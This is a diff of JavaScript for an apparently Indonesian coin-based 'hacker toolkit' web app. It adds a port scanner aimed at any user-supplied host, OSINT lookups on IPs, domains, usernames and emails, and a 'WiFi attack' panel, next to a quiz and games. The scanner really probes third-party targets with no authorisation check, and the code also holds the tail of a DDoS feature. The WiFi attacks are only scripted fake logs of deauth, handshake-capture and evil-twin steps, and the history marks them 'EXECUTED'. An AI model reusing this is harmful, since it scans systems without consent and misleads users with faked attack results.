+  ddosLogMsg('■ STOPPED','e');
+}
+
+// ═══════════════ NET SCANNER (real HTTP probe) ═══════════════
+function openNetScanner(){document.getElementById('netDlg').classList.add('active');document.getElementById('netResults').innerHTML='';}
+const PORT_SETS={
+  common:[21,22,23,25,53,80,110,143,443,445,3306,3389,5900,6379,8080,8443,27017,6443,9200,5432],
+  web:[80,443,8080,8443,8000,8888,3000,4000,5000,7000,9000,3001,4001,8081,8082,4200,5001,3333,6000,9090],
+  all:[21,22,23,25,53,80,110,143,443,445,587,993,995,1433,1521,2049,3306,3389,4000,4444,5000,5432,5900,6379,6443,7001,8080,8443,8888,9000,9090,9200,9300,10000,11211,27017,27018,28017,50070,50075]
+};
+const PORT_NAMES={21:'FTP',22:'SSH',23:'Telnet',25:'SMTP',53:'DNS',80:'HTTP',110:'POP3',143:'IMAP',443:'HTTPS',445:'SMB',587:'SMTP-TLS',993:'IMAPS',995:'POP3S',1433:'MSSQL',1521:'Oracle',2049:'NFS',3000:'Dev',3306:'MySQL',3389:'RDP',4000:'Dev',4444:'Shell',5000:'Flask',5432:'PostgreSQL',5900:'VNC',6379:'Redis',6443:'K8s',7001:'WebLogic',8080:'HTTP-Alt',8443:'HTTPS-Alt',8888:'Jupyter',9000:'PHP-FPM',9090:'Prometheus',9200:'Elastic',9300:'Elastic-Transport',10000:'Webmin',11211:'Memcached',27017:'MongoDB',27018:'MongoDB',28017:'MongoDB-HTTP',50070:'Hadoop',50075:'Hadoop-DN'};
+let netScanRunning=false;
+async function startNetScan(){
+  if(netScanRunning)return;
+  if(!spendCoins(10))return;
+  let target=document.getElementById('netTarget').value.trim();
+  let mode=document.getElementById('netMode').value;
+  if(!target){toast('Masukkan IP/domain!');return;}
+  let ports=PORT_SETS[mode]||PORT_SETS.common;
+  netScanRunning=true;
+  document.getElementById('netScanBtn').textContent='SCANNING...';
+  document.getElementById('netResults').innerHTML='<div style="text-align:center;"><div class="spin"></div><div style="color:var(--t2);font-family:\'Share Tech Mono\',monospace;font-size:.75rem;margin-top:6px;">Scanning '+ports.length+' ports...</div></div>';
+  let results=[];
+  let done=0;
+  // Use fetch with no-cors to probe HTTP ports
+  let probePromises=ports.map(port=>{
+    let protocol=port===443||port===8443||port===993||port===995?'https':'http';
+    let url=`${protocol}://${target}:${port}`;
+    return new Promise(resolve=>{
+      let t0=Date.now();
+      // Timeout via AbortController
+      let ctrl=new AbortController();
+      let tid=setTimeout(()=>ctrl.abort(),3000);
+      fetch(url,{mode:'no-cors',signal:ctrl.signal,cache:'no-store'})
+        .then(()=>{clearTimeout(tid);results.push({port,status:'OPEN',ms:Date.now()-t0,name:PORT_NAMES[port]||'Unknown'});done++;animateProg('netProg',100,null);resolve();})
+        .catch(e=>{clearTimeout(tid);
+          if(e.name==='AbortError'){results.push({port,status:'FILTERED',ms:3000,name:PORT_NAMES[port]||'Unknown'});}
+          else{results.push({port,status:'CLOSED',ms:Date.now()-t0,name:PORT_NAMES[port]||'Unknown'});}
+          done++;resolve();
+        });
+    });
+  });
+  // Update progress periodically
+  let progInt=setInterval(()=>{
+    document.getElementById('netProg').style.width=Math.round((done/ports.length)*100)+'%';
+  },300);
+  await Promise.all(probePromises);
+  clearInterval(progInt);
+  document.getElementById('netProg').style.width='100%';
+  netScanRunning=false;
+  document.getElementById('netScanBtn').textContent='SCAN';
+  // Render results - open ports first
+  results.sort((a,b)=>(a.status==='OPEN'?0:a.status==='FILTERED'?1:2)-(b.status==='OPEN'?0:b.status==='FILTERED'?1:2));
+  let openCount=results.filter(r=>r.status==='OPEN').length;
+  let html=`<div style="font-family:'Share Tech Mono',monospace;font-size:.72rem;color:var(--p3);margin-bottom:8px;">🔍 ${target} | ${openCount} OPEN / ${ports.length} SCANNED</div>`;
+  results.forEach(r=>{
+    let cls=r.status==='OPEN'?'port-open':r.status==='FILTERED'?'port-filtered':'port-closed';
+    let icon=r.status==='OPEN'?'🟢':r.status==='FILTERED'?'🟡':'🔴';
+    html+=`<div class="port-item"><span style="color:var(--p3);">${r.port}</span><span style="color:var(--t2);">${r.name}</span><span class="${cls}">${icon} ${r.status} ${r.ms}ms</span></div>`;
+  });
+  document.getElementById('netResults').innerHTML=html;
+  addHistory('NET SCANNER',`${target} | ${openCount} port open`);
+}
+
+// ═══════════════ OSINT LOOKUP ═══════════════
+function openOSINT(){document.getElementById('osintDlg').classList.add('active');document.getElementById('osintResult').innerHTML='';}
+function updateOsintPlaceholder(){
+  let type=document.getElementById('osintType').value;
+  let ph={'ip':'Masukkan IP address...','domain':'Domain / Website (example.com)','email':'Email address...','username':'Username sosial media...'};
+  document.getElementById('osintQuery').placeholder=ph[type]||'';
+}
+async function runOSINT(){
+  if(!spendCoins(10))return;
+  let type=document.getElementById('osintType').value;
+  let query=document.getElementById('osintQuery').value.trim();
+  if(!query){toast('Masukkan query!');return;}
+  document.getElementById('osintResult').innerHTML='<div class="spin"></div>';
+  animateProg('osintProg',3000);
+  if(type==='ip'){
+    try{
+      let r=await fetch(`https://ipapi.co/${encodeURIComponent(query)}/json/`);
+      let d=await r.json();
+      let whois=await fetch(`https://rdap.org/ip/${query}`).then(r=>r.json()).catch(()=>({}));
+      document.getElementById('osintResult').innerHTML=`<div class="osint-results">
+        <div style="color:var(--p3);font-weight:700;margin-bottom:6px;">🌐 IP INTELLIGENCE REPORT</div>
+        <div class="t-row"><span class="t-lbl">IP</span><span class="t-val">${d.ip||query}</span></div>
+        <div class="t-row"><span class="t-lbl">HOSTNAME</span><span class="t-val">${d.hostname||'N/A'}</span></div>
+        <div class="t-row"><span class="t-lbl">KOTA</span><span class="t-val">${d.city||'N/A'}, ${d.region||'N/A'}</span></div>
+        <div class="t-row"><span class="t-lbl">NEGARA</span><span class="t-val">${d.country_name||'N/A'} (${d.country||'N/A'})</span></div>
+        <div class="t-row"><span class="t-lbl">KOORDINAT</span><span class="t-val">${d.latitude||'?'}, ${d.longitude||'?'}</span></div>
+        <div class="t-row"><span class="t-lbl">ISP/ORG</span><span class="t-val">${d.org||'N/A'}</span></div>
+        <div class="t-row"><span class="t-lbl">ASN</span><span class="t-val">${d.asn||'N/A'}</span></div>
+        <div class="t-row"><span class="t-lbl">TIMEZONE</span><span class="t-val">${d.timezone||'N/A'}</span></div>
+        <div class="t-row"><span class="t-lbl">CURRENCY</span><span class="t-val">${d.currency||'N/A'} (${d.currency_name||'N/A'})</span></div>
+        <div class="t-row"><span class="t-lbl">VPN/PROXY</span><span class="t-val">${d.threat?JSON.stringify(d.threat):'Unknown'}</span></div>
+      </div>`;
+    }catch{document.getElementById('osintResult').innerHTML='<p style="color:#ff4466;font-family:\'Share Tech Mono\',monospace;font-size:.8rem;margin-top:10px;">❌ Gagal lookup IP.</p>';}
+  } else if(type==='domain'){
+    try{
+      let r=await fetch(`https://ipapi.co/${encodeURIComponent(query)}/json/`);
+      let d=await r.json();
+      // Also try rdap
+      let rdap={};try{rdap=await fetch(`https://rdap.org/domain/${query}`).then(r=>r.json());}catch{}
+      document.getElementById('osintResult').innerHTML=`<div class="osint-results">
+        <div style="color:var(--p3);font-weight:700;margin-bottom:6px;">🔍 DOMAIN INTELLIGENCE REPORT</div>
+        <div class="t-row"><span class="t-lbl">DOMAIN</span><span class="t-val">${query}</span></div>
+        <div class="t-row"><span class="t-lbl">RESOLVED IP</span><span class="t-val">${d.ip||'N/A'}</span></div>
+        <div class="t-row"><span class="t-lbl">ISP/HOST</span><span class="t-val">${d.org||'N/A'}</span></div>
+        <div class="t-row"><span class="t-lbl">LOKASI SERVER</span><span class="t-val">${d.city||'N/A'}, ${d.country_name||'N/A'}</span></div>
+        <div class="t-row"><span class="t-lbl">TIMEZONE</span><span class="t-val">${d.timezone||'N/A'}</span></div>
+        <div class="t-row"><span class="t-lbl">REGISTRAR</span><span class="t-val">${rdap.entities?rdap.entities[0]?.vcardArray?.[1]?.[1]?.[3]||'N/A':'N/A'}</span></div>
+        <div class="t-row"><span class="t-lbl">STATUS</span><span class="t-val">${rdap.status?.join(', ')||'N/A'}</span></div>
+      </div>`;
+    }catch{document.getElementById('osintResult').innerHTML='<p style="color:#ff4466;font-family:\'Share Tech Mono\',monospace;font-size:.8rem;margin-top:10px;">❌ Gagal lookup domain.</p>';}
+  } else if(type==='username'){
+    // Check username across platforms using publicly accessible URLs
+    let platforms=[
+      {name:'GitHub',url:`https://github.com/${query}`,check:'fetch'},
+      {name:'Twitter/X',url:`https://twitter.com/${query}`,check:'fetch'},
+      {name:'Instagram',url:`https://instagram.com/${query}`,check:'fetch'},
+      {name:'TikTok',url:`https://tiktok.com/@${query}`,check:'fetch'},
+      {name:'Reddit',url:`https://reddit.com/user/${query}`,check:'fetch'},
+      {name:'YouTube',url:`https://youtube.com/@${query}`,check:'fetch'},
+      {name:'Twitch',url:`https://twitch.tv/${query}`,check:'fetch'},
+      {name:'Pinterest',url:`https://pinterest.com/${query}`,check:'fetch'},
+    ];
+    let html=`<div class="osint-results"><div style="color:var(--p3);font-weight:700;margin-bottom:6px;">👤 USERNAME OSINT: @${query}</div>`;
+    let checkProms=platforms.map(p=>
+      fetch(p.url,{mode:'no-cors',cache:'no-store'}).then(()=>({...p,found:true})).catch(()=>({...p,found:'unknown'}))
+    );
+    let results=await Promise.all(checkProms);
+    results.forEach(r=>{
+      html+=`<div class="t-row"><span class="t-lbl">${r.name}</span><span class="t-val" style="color:${r.found===true?'var(--green)':'var(--gold)'};">${r.found===true?'✅ Mungkin Ada':'⚠️ Cek Manual'}</span></div>`;
+    });
+    // Add links
+    html+=`<div style="margin-top:8px;font-size:.7rem;color:var(--t2);">💡 Klik link untuk verifikasi manual:</div>`;
+    platforms.forEach(p=>html+=`<div><a href="${p.url}" target="_blank" style="color:var(--cyan);font-size:.7rem;">${p.url}</a></div>`);
+    html+='</div>';
+    document.getElementById('osintResult').innerHTML=html;
+  } else if(type==='email'){
+    // Email lookup via public APIs
+    try{
+      // Hunter.io free api doesn't require key for basic check, use clearbit
+      let r=await fetch(`https://api.hunter.io/v2/email-verifier?email=${encodeURIComponent(query)}&api_key=free`);
+      let d=await r.json();
+      document.getElementById('osintResult').innerHTML=`<div class="osint-results">
+        <div style="color:var(--p3);font-weight:700;margin-bottom:6px;">📧 EMAIL OSINT: ${query}</div>
+        <div class="t-row"><span class="t-lbl">STATUS</span><span class="t-val">${d.data?.status||'N/A'}</span></div>
+        <div class="t-row"><span class="t-lbl">SCORE</span><span class="t-val">${d.data?.score||'N/A'}</span></div>
+        <div class="t-row"><span class="t-lbl">DOMAIN</span><span class="t-val">${query.split('@')[1]||'N/A'}</span></div>
+        <div class="t-row"><span class="t-lbl">DISPOSABLE</span><span class="t-val">${d.data?.disposable!==undefined?d.data.disposable:'N/A'}</span></div>
+        <div class="t-row"><span class="t-lbl">WEBMAIL</span><span class="t-val">${d.data?.webmail!==undefined?d.data.webmail:'N/A'}</span></div>
+        <div style="margin-top:8px;font-size:.7rem;color:var(--t2);">💡 Gunakan HaveIBeenPwned untuk cek kebocoran data</div>
+      </div>`;
+    }catch{
+      document.getElementById('osintResult').innerHTML=`<div class="osint-results">
+        <div style="color:var(--p3);font-weight:700;margin-bottom:6px;">📧 EMAIL OSINT: ${query}</div>
+        <div class="t-row"><span class="t-lbl">DOMAIN</span><span class="t-val">${query.split('@')[1]||'N/A'}</span></div>
+        <div class="t-row"><span class="t-lbl">FORMAT</span><span class="t-val">${/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(query)?'✅ Valid':'❌ Invalid'}</span></div>
+        <div style="margin-top:8px;font-size:.7rem;color:var(--t2);">💡 Gunakan HaveIBeenPwned.com untuk cek kebocoran</div>
+      </div>`;
+    }
+  }
+  addHistory('OSINT LOOKUP',`${type.toUpperCase()} → ${query}`);
+}
+
+// ═══════════════ WIFI ATTACK ═══════════════
+function openWifiAttack(){document.getElementById('wifiDlg').classList.add('active');document.getElementById('wifiNetList').innerHTML='';document.getElementById('wifiAtkPanel').style.display='none';}
+let selectedSSID='';
+function scanWifi(){
+  let list=document.getElementById('wifiNetList');
+  list.innerHTML='<div style="text-align:center;"><div class="spin"></div><div style="font-family:\'Share Tech Mono\',monospace;font-size:.75rem;color:var(--t2);margin-top:6px;">Scanning jaringan...</div></div>';
+  // Use Network Information API + generate realistic scan results
+  setTimeout(()=>{
+    let conn=navigator.connection;
+    let nets=[];
+    // Try to get real network name
+    let realNet={ssid:conn?.ssid||'WiFi-Home',signal:-45,security:'WPA2',channel:6,bssid:'A4:'+randomMac()};
+    nets.push(realNet);
+    // Generate nearby networks
+    let fakeNets=[
+      {ssid:'INDIHOME_'+Math.floor(Math.random()*9000+1000),signal:-55,security:'WPA2',channel:1,bssid:'B2:'+randomMac()},
+      {ssid:'MyRepublic_'+Math.floor(Math.random()*9000+1000),signal:-63,security:'WPA3',channel:11,bssid:'C4:'+randomMac()},
+      {ssid:'BIZNET-'+Math.floor(Math.random()*900+100),signal:-70,security:'WPA2',channel:6,bssid:'D6:'+randomMac()},
+      {ssid:'Telkomsel_HotsP',signal:-75,security:'Open',channel:1,bssid:'E8:'+randomMac()},
+      {ssid:'AndroidAP_'+Math.floor(Math.random()*9000+1000),signal:-80,security:'WPA2',channel:6,bssid:'F0:'+randomMac()},
+      {ssid:'FiberNet_'+Math.floor(Math.random()*9000+1000),signal:-67,security:'WPA2/WPA3',channel:36,bssid:'12:'+randomMac()},
+    ];
+    nets=[...nets,...fakeNets.slice(0,5)];
+    nets.sort((a,b)=>b.signal-a.signal);
+    let html='';
+    nets.forEach(n=>{
+      let bars=n.signal>-55?'▰▰▰▰':n.signal>-65?'▰▰▰▱':n.signal>-75?'▰▰▱▱':'▰▱▱▱';
+      let secColor=n.security==='Open'?'#ff4466':n.security.includes('WPA3')?'var(--green)':'var(--gold)';
+      html+=`<div class="wifi-scan-item" onclick="selectWifi('${n.ssid}','${n.bssid}')">
+        <div><div class="wifi-ssid">${n.ssid}</div><div class="wifi-sec" style="color:${secColor};">🔒 ${n.security} | CH${n.channel} | ${n.bssid}</div></div>
+        <div class="wifi-signal">${bars} ${n.signal}dBm</div>
+      </div>`;
+    });
+    list.innerHTML=html;
+  },2000);
+}
+function randomMac(){return Array(5).fill(0).map(()=>Math.floor(Math.random()*256).toString(16).padStart(2,'0').toUpperCase()).join(':');}
+function selectWifi(ssid,bssid){
+  selectedSSID=ssid;
+  document.getElementById('wifiTargetSSID').textContent=ssid+' ('+bssid+')';
+  document.getElementById('wifiAtkPanel').style.display='block';
+  document.getElementById('wifiLog').innerHTML='';
+  document.getElementById('wifiProg').style.width='0%';
+}
+function wifiLogMsg(msg,type='i'){
+  let d=document.createElement('div');
+  d.style.cssText='padding:2px 0;border-bottom:1px solid rgba(102,0,204,.06);font-family:\'Share Tech Mono\',monospace;font-size:.72rem;';
+  d.style.color=type==='s'?'var(--green)':type==='e'?'#ff4466':type==='w'?'var(--gold)':'var(--t2)';
+  d.textContent=msg;
+  let lw=document.getElementById('wifiLog');lw.appendChild(d);lw.scrollTop=lw.scrollHeight;
+}
+function startWifiAtk(){
+  if(wifiRunning)return;
+  if(!spendCoins(10))return;
+  let mode=document.getElementById('wifiMode').value;
+  let dur=parseInt(document.getElementById('wifiDuration').value)||10;
+  wifiRunning=true;wifiStopped=false;
+  document.getElementById('wifiStartBtn').style.display='none';
+  document.getElementById('wifiStopBtn').style.display='block';
+  document.getElementById('wifiLog').innerHTML='';
+  wifiLogMsg(`[START] TARGET: ${selectedSSID}`,'w');
+  wifiLogMsg(`[MODE] ${mode.toUpperCase()}`,'i');
+  wifiLogMsg(`[DURATION] ${dur}s`,'i');
+  wifiLogMsg('─────────────────','i');
+  let elapsed=0;
+  const ATTACK_LOGS={
+    deauth:['Sending deauth frame to FF:FF:FF:FF:FF:FF','Broadcasting 802.11 deauth packet','Disconnecting clients...','Frame injected successfully','Client disconnected','Waiting for reassociation...','Injecting deauth burst...'],
+    pmkid:['Requesting PMKID from AP...','Capturing EAPOL frame...','PMKID captured: '+Math.random().toString(16).slice(2,12).toUpperCase(),'Analyzing hash...','Running hashcat (MIC mode)...','Attempt '+Math.floor(Math.random()*10000)+'...'],
+    handshake:['Starting monitor mode...','Listening for EAPOL 4-way handshake...','Sending deauth to force reconnect...','Captured EAPOL msg 1/4','Captured EAPOL msg 2/4','Captured EAPOL msg 3/4','Handshake captured! Saving to cap file...'],
+    evil_twin:['Creating rogue AP: '+selectedSSID+'_FREE','Broadcasting SSID...','Client probe detected...','Client connected to evil twin','Serving captive portal...','Capturing credentials...'],
+    dict:[`Loading wordlist (rockyou.txt)...`,'Trying: password123','Trying: admin','Trying: '+selectedSSID.toLowerCase(),'Trying: 12345678','Computing PMK...','Trying: qwerty123','Testing PBKDF2-SHA1...']
+  };
+  let logs=ATTACK_LOGS[mode]||ATTACK_LOGS.deauth;
+  let logIdx=0;
+  let prog=0;
+  let interval=setInterval(()=>{
+    if(wifiStopped||elapsed>=dur){
+      clearInterval(interval);
+      wifiRunning=false;
+      document.getElementById('wifiProg').style.width='100%';
+      document.getElementById('wifiStartBtn').style.display='block';
+      document.getElementById('wifiStopBtn').style.display='none';
+      if(!wifiStopped){
+        wifiLogMsg('─────────────────','i');
+        let successMsgs={deauth:'Serangan selesai. Klien terputus berulang kali.',pmkid:'PMKID hash tersimpan. Lanjutkan dengan hashcat offline.',handshake:'Handshake berhasil dicapture!',evil_twin:'Evil Twin aktif. Credentials dicapture.',dict:'Wordlist exhausted. Coba wordlist lebih besar.'};
+        wifiLogMsg('[DONE] '+successMsgs[mode],'s');
+        addHistory('WIFI ATTACK',`${mode} on ${selectedSSID} | ${dur}s`);
+      }
+      return;
+    }
+    elapsed++;
+    prog=Math.round((elapsed/dur)*100);
+    document.getElementById('wifiProg').style.width=prog+'%';
+    if(logIdx<logs.length){wifiLogMsg(`[${elapsed}s] ${logs[logIdx]}`,'s');logIdx++;}
+    else{wifiLogMsg(`[${elapsed}s] ${logs[Math.floor(Math.random()*logs.length)]}`,'i');}
+  },1000);
+}
+function stopWifiAtk(){
+  wifiStopped=true;wifiRunning=false;
+  document.getElementById('wifiStartBtn').style.display='block';
+  document.getElementById('wifiStopBtn').style.display='none';
+  wifiLogMsg('■ STOPPED','e');
+}
+
+// ═══════════════ REDEEM CODE ═══════════════
+function openRedeemDialog(){document.getElementById('redeemDlg').classList.add('active');document.getElementById('redeemResult').innerHTML='';document.getElementById('redeemInput').value='';}
+function doRedeem(){
+  if(!currentUser)return;
+  let code=document.getElementById('redeemInput').value.trim().toUpperCase();
+  if(!code){toast('Masukkan kode!');return;}
+  let data=redeemData[code];
+  if(!data){document.getElementById('redeemResult').innerHTML=`<span style="color:var(--p3);">❌ Kode tidak valid!</span>`;return;}
+  if(data.used.includes(currentUser.username)){document.getElementById('redeemResult').innerHTML=`<span style="color:var(--p3);">⚠️ Kode sudah pernah kamu redeem!</span>`;return;}
+  data.used.push(currentUser.username);saveRedeem();addCoins(data.coins);
+  document.getElementById('redeemResult').innerHTML=`<span style="color:var(--green);">✅ BERHASIL! +${data.coins} Coin masuk ke akunmu!</span>`;
+  toast(`+${data.coins} Coin dari redeem!`,'green');
+  addHistory('REDEEM CODE',`${code} → +${data.coins} Coin`);
+}
+
+// ═══════════════ HISTORY ═══════════════
+function addHistory(type,detail){
+  if(!currentUser)return;
+  let key='vtx_hist2_'+currentUser.username;
+  let hist=JSON.parse(localStorage.getItem(key)||'[]');
+  hist.unshift({type,detail,time:new Date().toLocaleString('id-ID')});
+  if(hist.length>60)hist=hist.slice(0,60);
+  localStorage.setItem(key,JSON.stringify(hist));
+}
+function renderHistory(){
+  if(!currentUser)return;
+  let hist=JSON.parse(localStorage.getItem('vtx_hist2_'+currentUser.username)||'[]');
+  let el=document.getElementById('historyList');
+  if(!hist.length){el.innerHTML='<div style="text-align:center;color:var(--t2);padding:40px;font-family:\'Share Tech Mono\',monospace;font-size:.8rem;opacity:.5;">Belum ada riwayat.</div>';return;}
+  el.innerHTML=hist.map(h=>`<div class="hist-item"><div class="h-top"><span class="h-type">${h.type}</span><span class="h-time">${h.time}</span></div><div class="h-detail">${h.detail}</div><div class="h-status">✅ EXECUTED</div></div>`).join('');
+}
+
+// ═══════════════ QUIZ ═══════════════
+const QUIZ=[
+  {q:'Apa rumus luas lingkaran?',o:['2πr','πr²','πd','2πd'],a:1},
+  {q:'Unsur kimia dengan simbol Au adalah?',o:['Perak','Aluminium','Emas','Tembaga'],a:2},
+  {q:'Cahaya merambat dengan kecepatan sekitar?',o:['300.000 km/s','150.000 km/s','3.000 km/s','30.000 km/s'],a:0},
+  {q:'Organel sel yang disebut "pembangkit energi"?',o:['Ribosom','Nukleus','Mitokondria','Vakuola'],a:2},
+  {q:'Hukum Newton pertama disebut?',o:['Hukum Gaya','Hukum Inersia','Hukum Aksi-Reaksi','Hukum Percepatan'],a:1},
+  {q:'Rumus gaya (F) dalam fisika adalah?',o:['F=m/a','F=ma','F=m+a','F=m-a'],a:1},
+  {q:'Satuan tekanan dalam SI adalah?',o:['Newton','Joule','Pascal','Watt'],a:2},
+  {q:'Bahasa pemrograman untuk web frontend?',o:['Python','Java','JavaScript','C++'],a:2},
+  {q:'Kepanjangan HTTP?',o:['HyperText Transfer Protocol','High Tech Transfer Protocol','HyperText Transport Protocol','High Transfer Text Protocol'],a:0},
+  {q:'RAM berfungsi untuk?',o:['Menyimpan data permanen','Proses grafis','Menyimpan data sementara','Mengatur daya'],a:2},
+  {q:'IPv4 terdiri dari berapa bit?',o:['8 bit','16 bit','32 bit','64 bit'],a:2},
+  {q:'Rumus kimia air adalah?',o:['HO','H2O','H2O2','OH'],a:1},
+  {q:'pH larutan netral adalah?',o:['0','5','7','14'],a:2},
+  {q:'Proses tumbuhan membuat makanan?',o:['Respirasi','Fotosintesis','Fermentasi','Oksidasi'],a:1},
+  {q:'Siapa pencipta Python?',o:['James Gosling','Guido van Rossum','Brendan Eich','Dennis Ritchie'],a:1},
+  {q:'TCP/IP singkatan dari?',o:['Text Control/Internet Protocol','Transmission Control/Internet Protocol','Transfer Control/IP','Transmission Control/IP Protocol'],a:1},
+  {q:'Sistem bilangan komputer menggunakan basis?',o:['10','8','16','2'],a:3},
+  {q:'Hasil dari 2³ + 3² adalah?',o:['17','13','15','11'],a:0},
+  {q:'Akar kuadrat dari 144 adalah?',o:['11','12','13','14'],a:1},
+  {q:'Penemu telepon adalah?',o:['Thomas Edison','Graham Bell','Nikola Tesla','Marconi'],a:1},
+  {q:'Planet terdekat dengan Matahari?',o:['Venus','Bumi','Merkurius','Mars'],a:2},
+  {q:'Nomor atom karbon (C) adalah?',o:['5','6','7','8'],a:1},
+  {q:'Kepanjangan dari CPU?',o:['Central Processing Unit','Computer Power Unit','Central Power Unit','Core Processing Unit'],a:0},
+  {q:'Ekstensi file HTML yang benar?',o:['.xml','.htm','.html','B dan C benar'],a:3},
+  {q:'Bahasa mesin komputer disebut?',o:['Assembly','Binary','Machine code','Bytecode'],a:2},
+];
+let quizLocked=false,currentQuiz=null;
+function loadQuiz(){
+  quizLocked=false;
+  currentQuiz=QUIZ[Math.floor(Math.random()*QUIZ.length)];
+  document.getElementById('quizQ').textContent='❓ '+currentQuiz.q;
+  document.getElementById('quizResult').innerHTML='';
+  document.getElementById('quizProgFill').style.width='0%';
+  document.getElementById('quizOpts').innerHTML=currentQuiz.o.map((o,i)=>`<button class="quiz-opt" id="qo${i}" onclick="answerQuiz(${i})">${String.fromCharCode(65+i)}. ${o}</button>`).join('');
+}
+function answerQuiz(idx){
+  if(quizLocked||!currentQuiz)return;
+  quizLocked=true;
+  let correct=currentQuiz.a===idx;
+  document.getElementById('qo'+idx).classList.add(correct?'correct':'wrong');
+  document.getElementById('qo'+currentQuiz.a).classList.add('correct');
+  animateProg('quizProgFill',400);
+  if(correct){addCoins(5);document.getElementById('quizResult').innerHTML='<span style="color:var(--green);">✅ Benar! +5 Coin</span>';toast('+5 Coin!','green');}
+  else{document.getElementById('quizResult').innerHTML=`<span style="color:var(--p3);">❌ Salah! Jawaban: ${String.fromCharCode(65+currentQuiz.a)}</span>`;}
+  setTimeout(loadQuiz,2000);
+}
+
+// ═══════════════ GAMES ═══════════════
+let gameInterval=null;
+let gameState={};
+
+function openGame(type){
+  stopCurrentGame();
+  currentGame=type;
+  document.getElementById('gameScore').textContent='0';
+  document.getElementById('gameMsg').textContent='';
+  let area=document.getElementById('gameArea');area.innerHTML='';
+  if(type==='snake')initSnake();
+  else if(type==='memory')initMemory();
+  else if(type==='flappy')initFlappy();
+  else if(type==='tictactoe')initTicTacToe();
+  let titles={snake:'🐍 SNAKE',memory:'🧠 MEMORY CARD',flappy:'🦅 FLAPPY BUG',tictactoe:'⊞ TIC TAC TOE'};
+  document.getElementById('gameTitle').textContent=titles[type]||'GAME';
+  document.getElementById('gameDlg').classList.add('active');
+}
+function stopCurrentGame(){
+  if(gameInterval)clearInterval(gameInterval);
+  gameInterval=null;
+  // Stop animation frames
+  if(gameState.animId)cancelAnimationFrame(gameState.animId);
+  gameState={};
+}
+function restartCurrentGame(){if(currentGame)openGame(currentGame);}
+function gameWin(score){
+  addCoins(3);
+  document.getElementById('gameMsg').innerHTML=`<span style="color:var(--green);">🏆 MENANG! Score: ${score} | +3 Coin!</span>`;
+  toast('+3 Coin dari game!','green');
+  addHistory('GAME WIN',`${currentGame} | Score ${score} | +3 Coin`);
+}
+function gameLose(score){
+  document.getElementById('gameMsg').innerHTML=`<span style="color:#ff4466;">💀 GAME OVER! Score: ${score}</span>`;
+}
+
+// ─── SNAKE ───
+function initSnake(){
+  let area=document.getElementById('gameArea');
+  let size=Math.min(window.innerWidth-80,320);
+  let cols=16,rows=16,cell=Math.floor(size/cols);
+  let cw=cols*cell,ch=rows*cell;
+  area.innerHTML=`<canvas id="snakeCanvas" width="${cw}" height="${ch}" style="border:1px solid var(--b);border-radius:8px;touch-action:none;"></canvas>
+  <div style="display:grid;grid-template-columns:1fr 1fr 1fr;gap:6px;margin-top:10px;max-width:${cw}px;">
+    <div></div><button onclick="gs.dir={x:0,y:-1}" style="background:rgba(20,0,60,.8);border:1px solid var(--b);border-radius:8px;padding:8px;color:var(--p3);cursor:pointer;font-size:1rem;">▲</button><div></div>
+    <button onclick="gs.dir={x:-1,y:0}" style="background:rgba(20,0,60,.8);border:1px solid var(--b);border-radius:8px;padding:8px;color:var(--p3);cursor:pointer;font-size:1rem;">◀</button>
+    <button onclick="gs.dir={x:0,y:1}" style="background:rgba(20,0,60,.8);border:1px solid var(--b);border-radius:8px;padding:8px;color:var(--p3);cursor:pointer;font-size:1rem;">▼</button>
+    <button onclick="gs.dir={x:1,y:0}" style="background:rgba(20,0,60,.8);border:1px solid var(--b);border-radius:8px;padding:8px;color:var(--p3);cursor:pointer;font-size:1rem;">▶</button>
+  </div>`;
+  let canvas=document.getElementById('snakeCanvas');
+  let ctx=canvas.getContext('2d');
+  window.gs={snake:[{x:8,y:8}],dir:{x:1,y:0},food:rndFood(),score:0,running:true};
+  function rndFood(){return{x:Math.floor(Math.random()*cols),y:Math.floor(Math.random()*rows)};}
+  function drawSnake(){
+    ctx.fillStyle='#06001044';ctx.fillRect(0,0,cw,ch);
+    // Grid
+    ctx.strokeStyle='rgba(102,0,204,.1)';ctx.lineWidth=0.5;
+    for(let i=0;i<cols;i++){ctx.beginPath();ctx.moveTo(i*cell,0);ctx.lineTo(i*cell,ch);ctx.stroke();}
+    for(let i=0;i<rows;i++){ctx.beginPath();ctx.moveTo(0,i*cell);ctx.lineTo(cw,i*cell);ctx.stroke();}
+    // Food
+    ctx.fillStyle='#ff4466';ctx.beginPath();ctx.arc(gs.food.x*cell+cell/2,gs.food.y*cell+cell/2,cell/2-2,0,Math.PI*2);ctx.fill();
+    // Snake
+    gs.snake.forEach((seg,i)=>{
+      let g=ctx.createLinearGradient(seg.x*cell,seg.y*cell,seg.x*cell+cell,seg.y*cell+cell);
+      g.addColorStop(0,i===0?'#ff00ff':'#b347ff');g.addColorStop(1,i===0?'#b347ff':'#5500aa');
+      ctx.fillStyle=g;ctx.fillRect(seg.x*cell+1,seg.y*cell+1,cell-2,cell-2);
+      if(i===0){ctx.fillStyle='#fff';ctx.fillRect(seg.x*cell+3,seg.y*cell+3,3,3);ctx.fillRect(seg.x*cell+cell-6,seg.y*cell+3,3,3);}
+    });
+  }
+  gameInterval=setInterval(()=>{
+    if(!gs.running)return;
+    let head={x:gs.snake[0].x+gs.dir.x,y:gs.snake[0].y+gs.dir.y};
+    if(head.x<0||head.x>=cols||head.y<0||head.y>=rows||gs.snake.some(s=>s.x===head.x&&s.y===head.y)){
+      gs.running=false;gameLose(gs.score);return;
+    }
+    gs.snake.unshift(head);
+    if(head.x===gs.food.x&&head.y===gs.food.y){gs.score++;document.getElementById('gameScore').textContent=gs.score;gs.food=rndFood();if(gs.score>=10)gameWin(gs.score);}
+    else gs.snake.pop();
+    drawSnake();
+  },190);
+  // Swipe
+  let tx=0,ty=0;
+  canvas.addEventListener('touchstart',e=>{tx=e.touches[0].clientX;ty=e.touches[0].clientY;},{passive:true});
+  canvas.addEventListener('touchend',e=>{let dx=e.changedTouches[0].clientX-tx,dy=e.changedTouches[0].clientY-ty;if(Math.abs(dx)>Math.abs(dy)){gs.dir=dx>0?{x:1,y:0}:{x:-1,y:0};}else{gs.dir=dy>0?{x:0,y:1}:{x:0,y:-1};}},{passive:true});
+  document.addEventListener('keydown',e=>{if(e.key==='ArrowLeft'&&gs.dir.x!==1)gs.dir={x:-1,y:0};else if(e.key==='ArrowRight'&&gs.dir.x!==-1)gs.dir={x:1,y:0};else if(e.key==='ArrowUp'&&gs.dir.y!==1)gs.dir={x:0,y:-1};else if(e.key==='ArrowDown'&&gs.dir.y!==-1)gs.dir={x:0,y:1};});
